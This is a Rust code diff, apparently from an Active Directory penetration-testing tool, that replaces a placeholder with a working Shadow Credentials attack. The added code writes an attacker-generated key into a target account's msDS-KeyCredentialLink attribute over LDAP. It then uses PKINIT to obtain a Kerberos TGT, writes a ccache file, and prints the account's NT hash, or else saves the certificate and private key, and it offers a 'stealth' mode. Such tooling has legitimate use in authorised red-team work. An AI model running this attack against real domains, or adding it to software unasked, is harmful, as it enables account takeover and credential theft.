@@ -75,6 +75,12 @@ pub enum AddCommand {
     ShadowCredentials {
         /// sAMAccountName, DN or SID of the target
         target: String,
+        /// Output path prefix for PFX/PEM files (default: target name)
+        #[arg(long)]
+        path: Option<String>,
+        /// Save PFX only, skip PKINIT + UnPAC-the-hash
+        #[arg(long, default_value_t = false)]
+        stealth: bool,
     },
     /// Add property flags to userAccountControl
     Uac {
@@ -108,14 +114,8 @@ pub async fn run(cmd: &AddCommand, conn: &mut ConnectionHandler) -> anyhow::Resu
             println!("add dnsRecord: {} {} {} (not yet fully implemented)", name, dnstype, data);
             anyhow::bail!("add dnsRecord requires binary DNS record building — not yet implemented")
         }
-        AddCommand::ShadowCredentials { target } => {
-            println!(
-                "add shadowCredentials: {} (not yet fully implemented)",
-                target
-            );
-            anyhow::bail!(
-                "add shadowCredentials requires KeyCredentialLink + PKINIT — not yet implemented"
-            )
+        AddCommand::ShadowCredentials { target, path, stealth } => {
+            add_shadow_credentials(conn, target, path.as_deref(), *stealth).await
         }
         AddCommand::Uac { target, f } => add_uac(conn, target, f).await,
     }
@@ -327,4 +327,229 @@ async fn add_rbcd(
 
     println!("{} can now impersonate users on {} via S4U2Proxy", service, target);
     Ok(())
+}
+
+async fn add_shadow_credentials(
+    conn: &mut ConnectionHandler,
+    target: &str,
+    path: Option<&str>,
+    stealth: bool,
+) -> anyhow::Result<()> {
+    use crate::network::kerberos::keycredential::KeyCredential;
+
+    let ldap = conn.ldap().await?;
+
+    // Resolve target DN and sAMAccountName
+    let dn = ldap.dn_resolve(target).await?;
+    let entries = ldap
+        .search(
+            &dn,
+            "(objectClass=*)",
+            crate::network::LdapScope::Base,
+            vec!["sAMAccountName"],
+        )
+        .await?;
+    let sam = entries
+        .first()
+        .and_then(|e| e.attrs.get("sAMAccountName"))
+        .and_then(|v| v.first())
+        .map(|s| s.to_string())
+        .unwrap_or_else(|| target.to_string());
+
+    // Determine output path
+    let base_path = match path {
+        Some(p) => p.to_string(),
+        None => {
+            let clean = sam.trim_end_matches('$');
+            let mut rng_suffix = [0u8; 2];
+            getrandom::fill(&mut rng_suffix).expect("getrandom");
+            format!("{}_{}", clean, hex::encode(rng_suffix))
+        }
+    };
+
+    // Generate KeyCredential
+    let cred = KeyCredential::generate(&sam)
+        .map_err(|e| anyhow::anyhow!("KeyCredential generation failed: {}", e))?;
+
+    println!(
+        "KeyCredential generated with SHA256 of RSA key: {}",
+        cred.key_id_hex()
+    );
+
+    // Read current msDS-KeyCredentialLink values
+    let current_entries = ldap
+        .search(
+            &dn,
+            "(objectClass=*)",
+            crate::network::LdapScope::Base,
+            vec!["msDS-KeyCredentialLink"],
+        )
+        .await?;
+    let mut current_keys: Vec<String> = current_entries
+        .first()
+        .and_then(|e| e.attrs.get("msDS-KeyCredentialLink"))
+        .cloned()
+        .unwrap_or_default();
+
+    // Append our new credential
+    let dn_binary = cred.to_dn_binary_string(&dn);
+    current_keys.push(dn_binary.clone());
+
+    // Write back
+    let values: Vec<&str> = current_keys.iter().map(|s| s.as_str()).collect();
+    ldap.modify_replace(&dn, "msDS-KeyCredentialLink", values)
+        .await?;
+
+    println!("msDS-KeyCredentialLink updated on {}", target);
+
+    if stealth {
+        // Save PFX and PEM, skip PKINIT
+        let pfx_path = cred
+            .save_pfx(&base_path)
+            .map_err(|e| anyhow::anyhow!("{}", e))?;
+        println!("PFX saved: {}", pfx_path);
+
+        let (cert_path, key_path) = cred
+            .save_pem(&base_path)
+            .map_err(|e| anyhow::anyhow!("{}", e))?;
+        println!("Certificate: {}", cert_path);
+        println!("Private key: {}", key_path);
+    } else {
+        // Try PKINIT to get TGT + NT hash
+        let kdc_ip = if conn.conf.dc_ip.is_empty() { conn.conf.host.clone() } else { conn.conf.dc_ip.clone() };
+        let domain = conn.conf.domain.clone();
+
+        println!("Attempting PKINIT with generated certificate...");
+        match crate::network::kerberos::pkinit::get_tgt_pkinit(
+            &cred.cert_der,
+            &cred.privkey_der,
+            &sam,
+            &domain,
+            &kdc_ip,
+        )
+        .await
+        {
+            Ok((tgt, _truncated_key, nt_creds)) => {
+                // Save ccache
+                let ccache_path = format!("{}.ccache", base_path);
+                if let Err(e) = save_tgt_ccache(&tgt, &sam, &domain, &ccache_path) {
+                    eprintln!("Warning: could not save ccache: {}", e);
+                } else {
+                    println!("TGT saved: {}", ccache_path);
+                }
+
+                // Print NT hash if extracted
+                if let Some(creds) = nt_creds {
+                    for (cred_type, hash) in &creds {
+                        println!("{}: {}", cred_type, hash);
+                    }
+                } else {
+                    println!("NT hash extraction requires U2U — save PFX for manual extraction");
+                    let pfx_path = cred
+                        .save_pfx(&base_path)
+                        .map_err(|e| anyhow::anyhow!("{}", e))?;
+                    println!("PFX saved: {}", pfx_path);
+                }
+            }
+            Err(e) => {
+                eprintln!("PKINIT failed: {}", e);
+                eprintln!("The DC may not have a CA or PKINIT may not be enabled.");
+                // Always save PFX on PKINIT failure
+                let pfx_path = cred
+                    .save_pfx(&base_path)
+                    .map_err(|e| anyhow::anyhow!("{}", e))?;
+                println!("PFX saved: {}", pfx_path);
+
+                let (cert_path, key_path) = cred
+                    .save_pem(&base_path)
+                    .map_err(|e| anyhow::anyhow!("{}", e))?;
+                println!("Certificate: {}", cert_path);
+                println!("Private key: {}", key_path);
+                println!("Retry PKINIT manually on a KDC with a CA");
+            }
+        }
+    }
+
+    Ok(())
+}
+
+fn save_tgt_ccache(
+    tgt: &crate::network::kerberos::client::Tgt,
+    username: &str,
+    domain: &str,
+    path: &str,
+) -> Result<(), String> {
+    // Minimal ccache v4 file for the TGT
+    let realm = domain.to_uppercase();
+    let ticket_der =
+        picky_asn1_der::to_vec(&tgt.ticket).map_err(|e| format!("ticket encode: {}", e))?;
+
+    let mut out = Vec::new();
+
+    // File format version: 0x0504
+    out.extend_from_slice(&[0x05, 0x04]);
+
+    // Header length: 0 (no headers)
+    out.extend_from_slice(&0u16.to_be_bytes());
+
+    // Default principal: client
+    write_ccache_principal(&mut out, 1, &realm, &[username]);
+
+    // One credential entry
+    // client principal
+    write_ccache_principal(&mut out, 1, &realm, &[username]);
+    // server principal (krbtgt/REALM@REALM)
+    write_ccache_principal(&mut out, 2, &realm, &["krbtgt", &realm]);
+
+    // keyblock
+    let etype_u16 = tgt.session_key.enctype as u16;
+    out.extend_from_slice(&etype_u16.to_be_bytes());
+    out.extend_from_slice(&(tgt.session_key.contents.len() as u16).to_be_bytes());
+    out.extend_from_slice(&tgt.session_key.contents);
+
+    // authtime, starttime, endtime, renew_till (all as Unix timestamps)
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .unwrap()
+        .as_secs() as u32;
+    let end = now + 36000; // 10 hours
+    out.extend_from_slice(&now.to_be_bytes()); // authtime
+    out.extend_from_slice(&now.to_be_bytes()); // starttime
+    out.extend_from_slice(&end.to_be_bytes()); // endtime
+    out.extend_from_slice(&end.to_be_bytes()); // renew_till
+
+    // is_skey
+    out.push(0);
+
+    // ticket_flags (forwardable, renewable, proxiable)
+    out.extend_from_slice(&0x40e10000u32.to_be_bytes());
+
+    // addresses (0)
+    out.extend_from_slice(&0u32.to_be_bytes());
+
+    // authdata (0)
+    out.extend_from_slice(&0u32.to_be_bytes());
+
+    // ticket (DER)
+    out.extend_from_slice(&(ticket_der.len() as u32).to_be_bytes());
+    out.extend_from_slice(&ticket_der);
+
+    // second_ticket (0)
+    out.extend_from_slice(&0u32.to_be_bytes());
+
+    std::fs::write(path, &out).map_err(|e| format!("write ccache: {}", e))?;
+    Ok(())
+}
+
+fn write_ccache_principal(out: &mut Vec<u8>, name_type: u32, realm: &str, components: &[&str]) {
+    out.extend_from_slice(&name_type.to_be_bytes());
+    out.extend_from_slice(&(components.len() as u32).to_be_bytes());
+    // realm
+    out.extend_from_slice(&(realm.len() as u32).to_be_bytes());
+    out.extend_from_slice(realm.as_bytes());
+    // components
+    for c in components {
+        out.extend_from_slice(&(c.len() as u32).to_be_bytes());
+        out.extend_from_slice(c.as_bytes());
+    }
 }
